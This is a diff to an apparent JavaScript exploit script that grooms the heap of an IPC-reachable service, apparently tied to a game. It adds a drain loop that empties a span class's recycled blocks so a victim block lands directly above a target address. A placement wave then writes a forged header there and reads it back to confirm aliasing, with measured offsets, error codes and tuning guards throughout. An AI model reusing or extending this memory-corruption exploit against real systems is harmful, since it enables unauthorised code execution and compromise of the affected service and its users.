@@ -21,7 +21,7 @@
  *   5 synchronizer  -0x20            one chunk, no page
  *   5c page filled  -0xFE0           127 children in the permanent's page
  *   5d page release release=~0xCFB0   the block, the fine burst and the parking go together
- *   6 targets       ~10 x 0x1B30     then 0x328E02 at the domain cap
+ *   6 drain loop    drains to front  keeps spans open until one carves the region above P
  *   7 wave          sweep f=6..0               a class-42 page carved in the window
  *   7 trigger       reply=0x2eec02
  *   7 readback      aliased          the header landed at 0x1400000
@@ -181,6 +181,14 @@ const ORDER = {
  * a shape calibrated on a different heap.
  */
 const TARGET_BYTES_ESTIMATE = 0x1B30;
+/*
+ * The drain loop's guards. Each kept drain is 0x1B30 of the wave's working room, and past
+ * runs left the wave about 0xF0000, so the loop stops at DRAIN_MAX_SPANS even without a
+ * victim. Below WAVE_FREE_FLOOR_BYTES the sweep has no room for its own transients and the
+ * commit's dirty blocks, so the wave is skipped rather than fired into starvation.
+ */
+const DRAIN_MAX_SPANS = 40;
+const WAVE_FREE_FLOOR_BYTES = 0x80000;
 /*
  * The hold population. cmd 2 costs 0x1B48 and a session holds 499 of them (measured, the
  * 500th fails with 0xdbdabe02); 480 leaves margin. The commit's own block cache has to stay
@@ -1840,19 +1848,16 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
      * `before` is taken on a quiet heap.
      */
     /*
-     * One victim, two reads. The first target's entry cache is the lowest 0x1B30 carve of
-     * step 6, which the grooming places directly above P, so the aim's header lands in it:
-     * reading it before and after each attempt is the whole verdict. Reading every target
-     * cost the sweep its heap -- each successful read pins a block the previous attempt's
-     * flush had released, and twenty-two reads an attempt drained the ~1 MiB the wave
-     * leaves free until the service died mid-sweep (measured 2026-12-08). The candidate
-     * stays out of the set entirely: its cache was allocated before the shaping, far above
-     * the landing zone, so it can only ever read "original".
+     * One victim, two reads: the first span whose open charged pages is the block at
+     * P + 0x1000, so reading it before and after each attempt is the whole verdict. The
+     * drains stay out of the set -- they are the recycled blocks the loop pulled out of the
+     * class inventory, sitting wherever the game had left them, far from the landing zone.
+     * Reading more storages per attempt cost the sweep its heap: each read pins a block the
+     * previous attempt's flush had released, and twenty-two reads an attempt drained the
+     * ~1 MiB the wave leaves free until the service died mid-sweep (measured 2026-12-08).
      */
-    const readbackTargets = prepared ? prepared.readbackTargets || [] : [];
-    const readbackEntries = readbackTargets.length > 0
-        ? [{session: arena.session, object: readbackTargets[0]}]
-        : [];
+    const readbackEntry = prepared ? prepared.readbackVictim || null : null;
+    const readbackEntries = readbackEntry ? [readbackEntry] : [];
     const readbackBefore = readbackEntries.length > 0
         ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
         : null;
@@ -1861,10 +1866,10 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         sampleFree(readerSession, packet);
     }
 
-    note("7 readback: victims=" + readbackEntries.length +
-        " of " + readbackTargets.length + " target0=" +
+    note("7 readback: victim=" +
         (readbackBefore
-            ? String(readbackBefore[0].control) + "/" + String(readbackBefore[0].alias) : "?"));
+            ? String(readbackBefore[0].control) + "/" + String(readbackBefore[0].alias) : "?") +
+        " drains=" + (prepared ? prepared.readbackDrains || 0 : 0));
 
     const before = sampleFree(readerSession, packet);
 
@@ -2815,11 +2820,19 @@ async function runGroomingPipeline(readerSession, packet) {
     last = unparked;
 
     /*
-     * 6. Targets: the content storages that form the span above P. Nothing else is released
-     * between the parking and this point: the span has to be carved from the frontier, and any
-     * free span handed back first is a span it could take instead.
+     * 6. The drain loop. The span above P is not obtained by hoping: the span class serves its
+     * recycled blocks first, and every logged run served all ten targets from them ("cached"
+     * 580 times, "front" never), so the aim pointed at dead space. Every storage opened here
+     * and kept removes one recycled block from the class inventory, and the first open whose
+     * delta charges pages ("front") is the span carved from the retired region -- the block
+     * that starts at P + 0x1000, the victim by construction. The loop is its own measurement:
+     * each iteration logs its delta, so the inventory's depth and the cap's nature come out of
+     * this boot's log without a second run. Nothing is released between the parking and this
+     * point, for the same reason as before: a span handed back is a span the class could take
+     * instead.
      */
     const targets = [];
+    const drainArenas = [];
 
     /*
      * The pair that once produced a page carve in the guards' dose: fill the old slab with six
@@ -2855,29 +2868,78 @@ async function runGroomingPipeline(readerSession, packet) {
         " spawn=" + slabSpawned +
         " free=" + hex(slabSample.ok ? slabSample.free : 0));
 
-    for (let index = 0; index < ORDER.targets; index++) {
-        const beforeTarget = sampleFree(readerSession, packet);
-        const opened = openDomainCommand(arena.session, arena.root, HEAVY_CMD, packet);
+    let drainSession = arena;
+    let drainOnSession = 0;
+    let victim = null;
+    let capResult = 0;
+
+    while (!victim && targets.length < DRAIN_MAX_SPANS) {
+        const beforeDrain = sampleFree(readerSession, packet);
+        const opened = openDomainCommand(drainSession.session, drainSession.root, HEAVY_CMD, packet);
 
         if (!opened.ok) {
-            note("PIPELINE: target " + index + " failed result=" + hex(opened.result) +
+            const capped = opened.result === 0x328E02;
+
+            /*
+             * A cap reply from a session that already served one storage means its table is
+             * full: spill to a fresh arena and keep draining there. The same reply on a fresh
+             * arena means the cap follows the storages themselves, service-side, and no
+             * session can go further.
+             */
+            if (capped && drainOnSession > 0) {
+                const spill = createArena(packet);
+
+                if (spill) {
+                    drainArenas.push(spill);
+                    drainSession = spill;
+                    drainOnSession = 0;
+                    note("6 drain: session table full, spilled to a fresh arena");
+                    continue;
+                }
+
+                note("PIPELINE: drain spill failed, no fresh arena could be opened");
+                break;
+            }
+
+            if (capped) {
+                capResult = opened.result;
+            }
+
+            note("PIPELINE: drain " + targets.length + " failed result=" + hex(opened.result) +
                 " transport=" + hex(opened.transport));
             break;
         }
 
-        const afterTarget = sampleFree(readerSession, packet);
-        const delta = beforeTarget.ok && afterTarget.ok
-            ? beforeTarget.free - afterTarget.free : null;
+        const afterDrain = sampleFree(readerSession, packet);
+        const delta = beforeDrain.ok && afterDrain.ok ? beforeDrain.free - afterDrain.free : null;
+        const cost = classifyTargetCost(delta, TARGET_BYTES_ESTIMATE);
+        const entry = {session: drainSession.session, object: opened.object};
 
-        note("6 target " + index + ": delta=" + (delta === null ? "?" : signedHex(delta)) +
-            " " + classifyTargetCost(delta, TARGET_BYTES_ESTIMATE));
+        note("6 drain " + targets.length + ": delta=" + (delta === null ? "?" : signedHex(delta)) +
+            " " + cost);
 
-        targets.push(opened.object);
+        targets.push(entry);
+        drainOnSession += 1;
+
+        if (cost === "front") {
+            victim = entry;
+        } else if (drainOnSession >= ORDER.targets) {
+            /*
+             * The per-session guard only trips if the cap reply stops coming: the table's
+             * size model is off, and the next open would be a guess.
+             */
+            note("PIPELINE: drain guard reached without a cap reply");
+            break;
+        }
     }
 
     const targeted = sampleFree(readerSession, packet);
 
-    await step("6 targets", targeted, "storages=" + targets.length);
+    const drainSummary = "drains=" + (victim ? targets.length - 1 : targets.length) +
+        " victim=" + (victim ? "front" : "none") +
+        (capResult ? " cap=" + hex(capResult) : "");
+
+    await step("6 targets", targeted, drainSummary);
     last = targeted;
 
     /*
@@ -2907,19 +2969,40 @@ async function runGroomingPipeline(readerSession, packet) {
     pageBlock.push(synchronizer.objects[ORDER.synchronizerPermanent]);
 
     /*
-     * The readback set: the candidate (a session handle, opened at arm) plus every step 6
-     * target. The targets are the storages the forged header can reach -- their entry caches
-     * are what the grooming places directly above P -- and the candidate's own cache was
-     * allocated before the shaping, far above the landing zone, so it can only ever read
-     * "original". The targets are domain objects and the wave reads them through the arena
-     * session's table, not with the session-form ipcStorageRead that cannot address them.
+     * The readback set is the victim alone: the first span whose open charged pages is the
+     * block the grooming left at P + 0x1000, so the aim's header lands in it and no other
+     * storage can be reached. The drains sit wherever the game had left their recycled
+     * blocks, far from the landing zone, and the candidate's cache predates the shaping:
+     * neither can ever read anything but "original". The victim is a domain object on its
+     * arena's table, read through that session, not with the session-form ipcStorageRead
+     * that cannot address it.
      */
     if (wave) {
-        wave.readbackTargets = targets;
+        wave.readbackVictim = victim;
+        wave.readbackDrains = victim ? targets.length - 1 : targets.length;
     }
 
-    const fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
-        prepared: wave});
+    /*
+     * Without a victim the wave is pointless: the aim would write into free space and every
+     * attempt would read "original" whatever f does. The same skip fires when the drain loop
+     * ate the wave's working room, because a starved sweep crashes the service instead of
+     * measuring anything.
+     */
+    let fired;
+
+    if (victim && targeted.ok && targeted.free >= WAVE_FREE_FLOOR_BYTES) {
+        fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
+            prepared: wave});
+    } else {
+        if (victim) {
+            note("PIPELINE: free=" + hex(targeted.ok ? targeted.free : 0) +
+                " is under the wave floor " + hex(WAVE_FREE_FLOOR_BYTES) + ", the wave is skipped");
+        } else {
+            note("PIPELINE: no front span was carved, the aim would hit dead space, the wave is skipped");
+        }
+
+        fired = {last, kick: {ok: false, objects: []}};
+    }
 
     last = fired.last;
 
@@ -2932,7 +3015,9 @@ async function runGroomingPipeline(readerSession, packet) {
      * starts from the state the first one found.
      */
     hold.forEach(item => closeDomainObjectNow(item.session, item.object, packet));
-    targets.forEach(handle => closeHandle(handle));
+    /* The drains and the victim are domain objects on their arena's table, never raw handles. */
+    targets.forEach(entry => closeDomainObjectNow(entry.session, entry.object, packet));
+    drainArenas.forEach(spill => closeHandle(spill.session));
     releaseBurst(fired.kick, packet);
     releaseBurst(pin, packet);
     releaseBurst(fine, packet);
@@ -2944,8 +3029,19 @@ async function runGroomingPipeline(readerSession, packet) {
     light.forEach(object => closeDomainObjectNow(arena.session, object, packet));
 
     if (wave) {
-        wave.guards.forEach(guard => closeHandle(guard.handle));
-        wave.drainers.forEach(drainer => closeHandle(drainer.handle));
+        /* A guard or drainer never cloned at wave time still carries its handle = 1
+         * placeholder, and handle 1 belongs to whoever owns it: closing a stranger's handle
+         * would free a live object. Only real clones pass. */
+        wave.guards.forEach(guard => {
+            if (guard.handle > 1) {
+                closeHandle(guard.handle);
+            }
+        });
+        wave.drainers.forEach(drainer => {
+            if (drainer.handle > 1) {
+                closeHandle(drainer.handle);
+            }
+        });
 
         if (wave.padHandle) {
             closeHandle(wave.padHandle);
